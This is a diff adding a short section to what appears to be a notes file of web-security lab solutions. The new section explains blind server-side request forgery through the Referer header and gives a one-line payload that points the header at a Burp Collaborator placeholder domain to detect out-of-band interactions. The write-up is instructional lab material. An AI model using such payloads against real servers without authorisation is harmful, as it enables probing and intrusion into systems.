@@ -407,6 +407,17 @@ Delete carlos:
 
 ---
 
+### Blind SSRF with out-of-band detection
+
+**Methodology:** The `Referer` header is fetched server-side. Replace it with a Burp Collaborator domain and poll to confirm the blind SSRF via DNS/HTTP interactions.
+
+**Payload(s):**
+```
+Referer: http://BURP-COLLABORATOR-SUBDOMAIN
+```
+
+---
+
 ## Web cache poisoning
 
 ### Web cache poisoning via an unkeyed query parameter
